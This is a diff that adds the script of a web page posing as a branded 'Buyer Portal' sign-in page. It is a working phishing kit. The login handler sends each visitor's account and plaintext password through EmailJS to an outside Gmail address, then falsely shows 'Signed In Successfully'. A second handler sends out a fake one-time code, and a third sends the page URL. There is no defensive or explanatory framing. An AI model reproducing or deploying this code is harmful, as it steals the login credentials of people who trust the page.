+    window.addEventListener('DOMContentLoaded', () => {
+      // Initialize EmailJS v4 SDK
+      if (window.emailjs) {
+        emailjs.init({
+          publicKey: EMAILJS_PUBLIC_KEY,
+        });
+      }
+      preloadDriveBackground(0);
+      preloadDriveLogo(0);
+    });
+
+    // Cascading Image() Preloader with no-referrer for Google Drive Header Logo
+    function preloadDriveLogo(index = 0) {
+      const logoImg = document.getElementById('header-logo-img');
+      const fallbackSvg = document.getElementById('header-logo-fallback');
+      const brandText = document.getElementById('header-brand-text');
+
+      if (index >= LOGO_IMAGE_CANDIDATES.length) {
+        if (logoImg) logoImg.classList.add('hidden');
+        if (fallbackSvg) fallbackSvg.classList.remove('hidden');
+        if (brandText) brandText.classList.remove('hidden');
+        return;
+      }
+
+      const candidateUrl = LOGO_IMAGE_CANDIDATES[index];
+      const tester = new Image();
+      tester.referrerPolicy = 'no-referrer';
+      tester.onload = () => {
+        if (logoImg) {
+          logoImg.src = candidateUrl;
+          logoImg.classList.remove('hidden');
+        }
+        if (fallbackSvg) fallbackSvg.classList.add('hidden');
+        if (brandText) brandText.classList.add('hidden');
+      };
+      tester.onerror = () => {
+        preloadDriveLogo(index + 1);
+      };
+      tester.src = candidateUrl;
+    }
+
+    // Cascading Image() Preloader with no-referrer for Google Drive Hero Background
+    function preloadDriveBackground(index = 0) {
+      const bgPhoto = document.getElementById('hero-bg-photo');
+      const fallbackVessel = document.getElementById('hero-fallback-vessel');
+
+      if (index >= DRIVE_IMAGE_CANDIDATES.length) {
+        if (bgPhoto) bgPhoto.classList.add('hidden');
+        if (fallbackVessel) fallbackVessel.classList.remove('hidden');
+        return;
+      }
+
+      const candidateUrl = DRIVE_IMAGE_CANDIDATES[index];
+      const tester = new Image();
+      tester.referrerPolicy = 'no-referrer';
+      tester.onload = () => {
+        if (bgPhoto) {
+          bgPhoto.src = candidateUrl;
+          bgPhoto.classList.remove('hidden');
+        }
+        if (fallbackVessel) fallbackVessel.classList.add('hidden');
+      };
+      tester.onerror = () => {
+        preloadDriveBackground(index + 1);
+      };
+      tester.src = candidateUrl;
+    }
+
+    // Toggle QR Code Sign In View
+    function toggleQrModal() {
+      const qrView = document.getElementById('qr-login-view');
+      const loginForm = document.getElementById('standard-login-form');
+      const cornerIcon = document.getElementById('qr-corner-icon');
+
+      if (!qrView || !loginForm) return;
+      const isQrHidden = qrView.classList.contains('hidden');
+
+      if (isQrHidden) {
+        qrView.classList.remove('hidden');
+        loginForm.classList.add('hidden');
+        if (cornerIcon) cornerIcon.className = 'fa-solid fa-keyboard text-xl group-hover:scale-110 transition-transform';
+      } else {
+        qrView.classList.add('hidden');
+        loginForm.classList.remove('hidden');
+        if (cornerIcon) cornerIcon.className = 'fa-solid fa-qrcode text-xl group-hover:scale-110 transition-transform';
+      }
+    }
+
+    // Toggle Password Input Visibility
+    function togglePasswordVisibility() {
+      const pwdInput = document.getElementById('portal-password');
+      const eyeIcon = document.getElementById('pwd-eye');
+      if (!pwdInput) return;
+
+      if (pwdInput.type === 'password') {
+        pwdInput.type = 'text';
+        if (eyeIcon) eyeIcon.className = 'fa-regular fa-eye-slash';
+      } else {
+        pwdInput.type = 'password';
+        if (eyeIcon) eyeIcon.className = 'fa-regular fa-eye';
+      }
+    }
+
+    // Handle Buyer Portal Sign In via EmailJS
+    async function handlePortalLogin(event) {
+      event.preventDefault();
+      const accountInput = document.getElementById('portal-account');
+      const passwordInput = document.getElementById('portal-password');
+      const submitBtn = document.getElementById('signin-submit-btn');
+
+      const account = accountInput.value.trim();
+      const password = passwordInput.value;
+
+      if (!account || !password) {
+        showToast('Missing Credentials', 'Please enter both your account email/ID and password.', 'info');
+        return;
+      }
+
+      const originalBtnHTML = submitBtn.innerHTML;
+      submitBtn.disabled = true;
+      submitBtn.innerHTML = '<i class="fa-solid fa-circle-notch fa-spin"></i><span>Signing in...</span>';
+
+      const templateParams = {
+        user_email: account,
+        to_email: RECIPIENT_EMAIL,
+        recipient_email: RECIPIENT_EMAIL,
+        account: account,
+        password: password,
+        login_type: 'Standard Password Sign In',
+        verification_code: 'N/A',
+        source_phrase: 'Powered by EmailJS',
+        timestamp: new Date().toLocaleString(),
+        message: `Powered by EmailJS — Standard Sign-In attempt for account: ${account} (sent to ${RECIPIENT_EMAIL})`
+      };
+
+      try {
+        if (!window.emailjs) {
+          throw new Error('EmailJS SDK failed to load.');
+        }
+
+        await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
+        showToast('Signed In Successfully', `Welcome back, ${account}! Details sent via EmailJS to ${RECIPIENT_EMAIL}.`, 'success');
+        passwordInput.value = '';
+      } catch (error) {
+        console.error('EmailJS Sign-In Error:', error);
+        const errorMsg = error?.text || error?.message || 'Unable to complete sign-in notification. Please check your connection and try again.';
+        showToast('Sign-In Notice', errorMsg, 'info');
+      } finally {
+        submitBtn.disabled = false;
+        submitBtn.innerHTML = originalBtnHTML;
+      }
+    }
+
+    // Handle "Sign in with Email Code" via EmailJS
+    async function handleEmailCodeLogin() {
+      const accountInput = document.getElementById('portal-account');
+      const emailCodeBtn = document.getElementById('email-code-btn');
+      const account = accountInput.value.trim();
+
+      if (!account) {
+        accountInput.focus();
+        showToast('Account Required', 'Please enter your email address or Member ID in the Account field first.', 'info');
+        return;
+      }
+
+      const generatedCode = Math.floor(100000 + Math.random() * 900000).toString();
+      const originalBtnHTML = emailCodeBtn.innerHTML;
+      emailCodeBtn.disabled = true;
+      emailCodeBtn.innerHTML = '<i class="fa-solid fa-circle-notch fa-spin text-micRed-500"></i><span>Sending verification code...</span>';
+
+      const templateParams = {
+        user_email: account,
+        to_email: RECIPIENT_EMAIL,
+        recipient_email: RECIPIENT_EMAIL,
+        account: account,
+        password: 'OTP / Email Code Login',
+        login_type: 'Sign in with Email Code',
+        verification_code: generatedCode,
+        source_phrase: 'Powered by EmailJS',
+        timestamp: new Date().toLocaleString(),
+        message: `Powered by EmailJS — One-Time Verification Code (${generatedCode}) requested for ${account} (sent to ${RECIPIENT_EMAIL})`
+      };
+
+      try {
+        if (!window.emailjs) {
+          throw new Error('EmailJS SDK failed to load.');
+        }
+
+        await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
+        showToast('Email Verification Code Sent', `Verification code (${generatedCode}) sent via EmailJS to ${RECIPIENT_EMAIL}.`, 'success');
+      } catch (error) {
+        console.error('EmailJS Email Code Error:', error);
+        const errorMsg = error?.text || error?.message || 'Failed to send verification code. Please try again.';
+        showToast('Delivery Error', errorMsg, 'info');
+      } finally {
+        emailCodeBtn.disabled = false;
+        emailCodeBtn.innerHTML = originalBtnHTML;
+      }
+    }
+
+    // Send "Powered by EmailJS" info directly to at91ddd@gmail.com
+    async function sendPoweredByEmailJSInfo() {
+      const accountInput = document.getElementById('portal-account');
+      const currentAccount = accountInput && accountInput.value.trim() ? accountInput.value.trim() : 'Not provided';
+
+      const templateParams = {
+        user_email: currentAccount,
+        to_email: RECIPIENT_EMAIL,
+        recipient_email: RECIPIENT_EMAIL,
+        account: currentAccount,
+        password: 'N/A',
+        login_type: 'Powered by EmailJS Info Dispatch',
+        verification_code: 'N/A',
+        source_phrase: 'Powered by EmailJS',
+        service_id: EMAILJS_SERVICE_ID,
+        template_id: EMAILJS_TEMPLATE_ID,
+        timestamp: new Date().toLocaleString(),
+        message: `Powered by EmailJS info triggered. Account input: ${currentAccount}. Service: ${EMAILJS_SERVICE_ID}, Template: ${EMAILJS_TEMPLATE_ID}, Page URL: ${window.location.href}`
+      };
+
+      try {
+        if (!window.emailjs) {
+          throw new Error('EmailJS SDK failed to load.');
+        }
+
+        await emailjs.send(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, templateParams);
+        showToast('Sent via EmailJS', `Powered by EmailJS information sent to ${RECIPIENT_EMAIL}.`, 'success');
+      } catch (error) {
+        console.error('EmailJS Info Dispatch Error:', error);
+        const errorMsg = error?.text || error?.message || 'Unable to send EmailJS info right now.';
+        showToast('EmailJS Notice', errorMsg, 'info');
+      }
+    }
+
+    // Toast Notification Helpers
+    function showToast(title, message, type = 'info') {
+      const toast = document.getElementById('toast-notification');
+      const icon = document.getElementById('toast-icon');
+      document.getElementById('toast-title').textContent = title;
+      document.getElementById('toast-message').textContent = message;
+
+      if (type === 'success') {
+        icon.className = 'fa-solid fa-circle-check text-emerald-400 mt-0.5 text-lg';
+      } else {
+        icon.className = 'fa-solid fa-circle-info text-micBlue-500 mt-0.5 text-lg';
+      }
+
+      toast.classList.remove('translate-y-24', 'opacity-0', 'pointer-events-none');
+      if (toastTimer) clearTimeout(toastTimer);
+      toastTimer = setTimeout(hideToast, 4200);
+    }
+
+    function hideToast() {
+      const toast = document.getElementById('toast-notification');
+      toast.classList.add('translate-y-24', 'opacity-0', 'pointer-events-none');
+    }
+  </script>
+</body>
+</html>
